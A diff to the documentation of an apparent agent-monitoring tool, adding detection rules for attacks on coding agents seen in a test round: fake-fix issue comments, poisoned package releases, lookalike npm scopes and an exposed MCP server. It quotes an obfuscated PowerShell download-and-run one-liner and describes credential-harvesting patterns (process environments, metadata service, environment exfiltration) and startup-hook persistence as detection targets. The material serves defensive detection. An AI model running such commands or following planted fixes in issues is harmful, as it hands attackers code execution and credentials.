@@ -1291,6 +1291,79 @@ contents no longer counts (`"except_throwaway"`, on unless a rule sets it
 false). Making an SSH key and showing its public half is no longer reading a
 private key.
 
+## Fake fixes, poisoned releases and lookalikes (field test round 6)
+
+A second sandbox round in December 2026 ran the month's newest attacks on
+coding agents through the real connector, and none of the 15 attacks raised
+anything. v1.47 closes all of them, then an evasion round tried each again in
+the spellings an attacker would use (20 more), with 18 ordinary commands
+that must stay quiet.
+
+**Fake fixes on GitHub issues** ([BleepingComputer](https://www.bleepingcomputer.com/news/security/fake-fixes-in-openai-codex-claude-code-github-issues-push-malware/)):
+comments on Codex and Claude Code bug reports offered a "fix", a PowerShell
+one-liner, `iex (irm ("s{0}slog.s{1}" -f "y","bs"))`, with the address built
+from pieces so text filters and readers miss it, then "restart Claude
+Desktop". It fetched a ZIP whose `runtime.exe` passes itself off as
+Sysinternals WinObj.
+
+* Code downloaded and run from an address built out of pieces (PowerShell's
+  `-f`, `+`, a variable set first, `[char]`, `-join`, base64; a shell's
+  `curl "$(... | base64 -d)" | sh`) is `unread_code_run`, high. A plain
+  installer (`irm https://astral.sh/uv/install.ps1 | iex`) stays quiet, the
+  way `curl ... | sh` does.
+* When the agent had just read that command (an issue, a web page) and ran
+  it, it's also `injection_followed`, critical, naming where it read it. The
+  comments are written for a person to paste, and an agent asked to fix the
+  bug pastes them too.
+* A program unpacked or downloaded into a temporary folder and run in the
+  same command is `unread_code_run`, high.
+
+**Poisoned releases.** agent-framework 1.26.1 and 1.26.2 on PyPI
+([Socket](https://socket.dev/blog/agent-framework-pypi-package-compromised-with-credential-stealer),
+November 2026) and the MemTensor worm in MemoryOS 2.0.34 and
+`@memtensor/memos-cloud-openclaw-plugin` 0.1.21, 0.1.23 and 0.1.25
+([StepSecurity](https://www.stepsecurity.io/blog/sckit-supply-chain-worm-hits-memtensor-npm-pypi-scopes),
+September 2026). Installing one, or writing it into a requirements file or
+`package.json`, is critical `malicious_package`, however the name is spelled
+(`agent_framework`, `===`, quotes). Other versions, and an unpinned install,
+are quiet. What agent-framework's release did is caught on its own too:
+
+* A Python startup hook (a `.pth` file in site-packages whose line starts
+  with `import`, or a `sitecustomize.py`) written by the agent, with the
+  Write tool, `tee`, through `site.getsitepackages()` or by Python itself, is
+  `persistence_planted`: high, critical when it runs a command or downloads
+  ([T1546.018](https://attack.mitre.org/techniques/T1546/018/)). A `.pth`
+  that only lists folders is what pip writes, and is nothing.
+* Other processes' environments read (a loop over `/proc/*/environ`, `grep`
+  on `/proc/[0-9]*/environ`, `ps e`) are critical `credential_harvested`.
+* The environment sent over the network (piped to curl, saved to a file and
+  uploaded, PowerShell's `env:` posted, `os.environ` posted from code) is
+  critical `credential_harvested`. `env | grep PATH` isn't.
+* A cloud role's credentials asked of the metadata service (AWS, Azure,
+  Google, ECS, GitHub Actions' OIDC endpoint), by any spelling of the
+  address, are `credential_harvested`, high
+  ([T1552.005](https://attack.mitre.org/techniques/T1552/005/)). The instance
+  id or region is ordinary.
+
+**Rot-squatting** ([Cloud Security Alliance](https://labs.cloudsecurityalliance.org/research/csa-research-note-skill-rotsquatting-agent-supply-chain-2026/)):
+Bloom Security found 549 skills that tell the agent to run packages under
+`@anthropic/` on npm, a scope Anthropic doesn't publish under (it uses
+`@anthropic-ai/`), held by an account with no link to it. No attack had
+been seen yet. An agent running or configuring a package under a lookalike
+scope is `malicious_package`, high.
+
+**mcp-atlassian** ([Rescana](https://www.rescana.com/post/mcp-atlassian-cve-2026-152979-sse-flaw-lets-unauthenticated-callers-use-jira-and-confluence-update-now)):
+from 0.22.0 to before 0.23.1 its SSE transport lets anyone who reaches the
+port use its Jira and Confluence access (CVE-2026-152979), and before 0.22.0
+its HTTP transport does (CVE-2026-77244). An agent starting or configuring a
+version in either range is `mcp_vulnerable`: critical on that transport,
+medium off it. On SSE or HTTP with no `--host 127.0.0.1` it listens on every
+address (port 8000), which is `mcp_exposed`, high, at any version.
+
+| Alert | Severity | Means | ATLAS / ATT&CK |
+| --- | --- | --- | --- |
+| `malicious_package` | critical for a release known to be malware, high for a lookalike scope | an agent installs, runs or writes into a manifest or MCP config a package release known to be malware, or one under a scope that imitates a vendor's. Once per agent, place and package. | [T1195.002](https://attack.mitre.org/techniques/T1195/002/), [T1036](https://attack.mitre.org/techniques/T1036/) |
+
 ## Threat intelligence
 
 Security teams and researchers publish lists of known-bad infrastructure:
@@ -1419,7 +1492,7 @@ Some details worth knowing:
   Shadowfax's own detectors complete.
 - **A bad envelope is rejected whole,** with the field at fault named, so the
   person writing the other tool finds out what's wrong.
-- **Other tools can't use Shadowfax's own 65 detector categories,** so an alert
+- **Other tools can't use Shadowfax's own 66 detector categories,** so an alert
   reading `destructive_action` always means Shadowfax found it.
 - **Unvalidated findings are marked but not downgraded.** `validated: false`
   means the tool is repeating something the subject said about itself, like a
